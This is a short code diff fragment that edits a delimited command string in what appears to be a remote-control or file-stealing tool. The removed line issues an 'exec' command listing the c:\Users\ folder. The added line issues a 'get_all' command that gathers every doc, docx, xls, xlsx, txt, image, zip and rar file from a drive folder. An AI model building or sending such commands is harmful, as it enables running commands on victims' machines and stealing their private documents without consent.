@@ -21,7 +21,7 @@ string+="";
 
 
 
-     string+="^^_^^`exec`dir c:\Users\`^^_^^"
+     string+="^^_^^`get_all`e:\hangro\`jpg;doc;docx;xls;xlsx;png;txt;zip;rar`^^_^^"
 
 
 
